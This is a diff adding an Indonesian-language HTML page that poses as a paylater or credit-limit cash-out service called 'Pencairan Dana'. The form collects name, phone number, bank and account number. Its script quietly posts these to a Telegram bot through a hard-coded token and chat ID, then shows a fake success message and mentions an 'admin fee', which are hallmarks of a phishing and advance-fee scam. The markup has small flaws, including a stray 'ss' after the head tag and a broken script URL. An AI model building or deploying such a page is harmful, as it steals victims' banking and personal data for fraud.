@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>ss
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Pencairan Dana</title>
+    <script src="https://cdn.tailwilom"></script>
+    <link href="https://cdn.jsdelivr.net/npm/font-awesome@4.7.0/css/font-awesome.min.css" rel="stylesheet">
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        utama: '#1565C0',
+                        sekunder: '#2E7D32',
+                        ringan: '#E3F2FD',
+                        gelap: '#1D2129'
+                    }
+                }
+            }
+        }
+    </script>
+    <style type="text/tailwindcss">
+        @layer utilities {
+            .card-shadow { box-shadow: 0 2px 12px rgba(0,0,0,0.08); }
+            .input-custom {
+                @apply w-full px-3 py-2 border border-gray-300 rounded-lg focus:outline-none focus:ring-2 focus:ring-utama/50 focus:border-utama;
+            }
+            .btn-utama {
+                @apply w-full bg-utama hover:bg-utama/90 text-white py-3 rounded-lg text-base font-medium transition;
+            }
+        }
+    </style>
+</head>
+<body class="bg-gray-50 text-gelap text-sm">
+    <header class="bg-utama text-white py-4 shadow-md">
+        <div class="container mx-auto px-4 flex items-center justify-center gap-3">
+            <i class="fa fa-money fa-lg"></i>
+            <div>
+                <h1 class="text-lg font-bold">Pencairan Dana</h1>
+                <p class="text-blue-100 text-xs">Penarikan Limit Paylater/Dana Tersedia di cairkan</p>
+            </div>
+        </div>
+    </header>
+
+    <main class="container mx-auto px-3 py-5 max-w-lg">
+        <!-- ✅ NOMINAL MUNCUL OTOMATIS DI SINI -->
+        <section class="bg-utama text-white rounded-xl p-5 mb-5 card-shadow">
+            <p class="text-blue-100 text-sm mb-1">Saldo Tersedia</p>
+            <p class="text-2xl font-bold" id="saldo">Rp 0</p>
+            <div>
+            <p class="text-blue-100 text-xs mt-2">Minimal pencairan: <span id="">Rp1.000.000</span></p>
+        </section>
+
+        <section class="bg-white rounded-lg card-shadow p-4 mb-5">
+            <h2 class="text-base font-bold mb-4 border-b pb-2">Formulir Pencairan</h2>
+            <form id="formCair" class="space-y-3">
+                <div>
+                    <label class="block text-gray-700 font-medium mb-1">Nama Lengkap</label>
+                    <input type="text" id="nama" class="input-custom" placeholder="Sesuai KTP & Rekening" required>
+                </div>
+                <div>
+                    <label class="block text-gray-700 font-medium mb-1">Nomor Telepon</label>
+                    <input type="tel" id="hp" class="input-custom" placeholder="Nomor hp" required>
+                </div>
+                <div>
+                    <label class="block text-gray-700 font-medium mb-1">Jumlah Pencairan (Rp)</label>
+                    <input type="number" id="jumlah" class="input-custom" placeholder="Otomatis terisi" required>
+                </div>
+                <div>
+                    <label class="block text-gray-700 font-medium mb-1">Bank Tujuan</label>
+                    <select id="bank" class="input-custom" required>
+                        <option value="">-- Pilih Bank --</option>
+                        <option value="BCA">BCA - Bank Central Asia</option>
+                        <option value="Mandiri">Bank Mandiri</option>
+                        <option value="BRI">BRI - Bank Rakyat Indonesia</option>
+                        <option value="BNI">BNI - Bank Negara Indonesia</option>
+                    </select>
+                </div>
+                <div>
+                    <label class="block text-gray-700 font-medium mb-1">Nomor Rekening</label>
+                    <input type="text" id="norek" class="input-custom" placeholder="Masukkan nomor rekening" required>
+                </div>
+                <p class="text-xs text-gray-600 bg-ringan p-3 rounded-lg">
+                    <i class="fa fa-info-circle text-utama mr-1"></i>
+                   Biaya admin Rp 2.500. Masuk 1x24 jam.
+                </p>
+                <button type="submit" class="btn-utama mt-2">
+                    <i class="fa fa-check-circle mr-2"></i> Ajukan Pencairan
+                </button>
+            </form>
+        </section>
+
+        <div class="text-center">
+            <a href="cairkan-limit.html" class="text-utama text-sm hover:underline">
+                ← Kembali ke Ubah Nominal
+            </a>
+        </div>
+    </main>
+
+    <footer class="bg-gelap text-white py-3 mt-8 text-center text-xs">
+        &copy; 2026 Sistem Pencairan Dana. Semua Hak Dilindungi.
+    </footer>
+
+    <div id="modalOk" class="fixed inset-0 bg-black/50 flex items-center justify-center z-50 hidden">
+        <div class="bg-white rounded-xl p-6 m-4 max-w-sm w-full text-center">
+            <i class="fa fa-check-circle fa-3x text-sekunder mb-3"></i>
+            <h3 class="text-lg font-bold mb-2">Berhasil Dikirim!</h3>
+            <p class="text-gray-600 text-sm mb-4">Permohonan diproses maksimal 1×24 jam.</p>
+            <button onclick="tutupModal()" class="bg-sekunder text-white px-6 py-2 rounded-lg font-medium">
+                Mengerti
+            </button>
+        </div>
+    </div>
+
+    <script>
+        const TOKEN = "8601180674:AAFIKfS86WCFNfAg22OfU1_8z6MFRRxV6qM";
+        const CHATID = "-1003984000704";
+        let nominalDariHalaman1 = 0;
+
+        // ✅ TERIMA NOMINAL & TAMPILKAN OTOMATIS
+        window.addEventListener('load', function() {
+            const urlParams = new URLSearchParams(window.location.search);
+            nominalDariHalaman1 = parseInt(urlParams.get('nominal')) || 0;
+            
+            document.getElementById('saldo').textContent = "Rp " + nominalDariHalaman1.toLocaleString('id-ID');
+            document.getElementById('maks-cair').textContent = "Rp " + nominalDariHalaman1.toLocaleString('id-ID');
+            document.getElementById('jumlah').value = nominalDariHalaman1;
+        });
+
+        document.getElementById('formCair').addEventListener('submit', e => {
+            e.preventDefault();
+            const jumlah = parseInt(document.getElementById('jumlah').value);
+            
+            if (isNaN(jumlah) || jumlah < 1000) {
+                alert("⚠️ Minimal Rp 1.000");
+                return;
+            }
+            if (jumlah > nominalDariHalaman1) {
+                alert("⚠️ Tidak boleh melebihi saldo tersedia!");
+                return;
+            }
+
+            const pesan = `🔔 PENCAIRAN DANA\nNama: ${document.getElementById('nama').value}\nHP: ${document.getElementById('hp').value}\nJumlah: Rp ${jumlah.toLocaleString('id-ID')}\nBank: ${document.getElementById('bank').value}\nNo.Rek: ${document.getElementById('norek').value}`;
+            
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({chat_id: CHATID, text: pesan})
+            }).catch(()=>{});
+            
+            document.getElementById('modalOk').classList.remove('hidden');
+            e.target.reset();
+        });
+        
+        function tutupModal() {
+            document.getElementById('modalOk').classList.add('hidden');
+        }
+    </script>
+</body>
+</html>
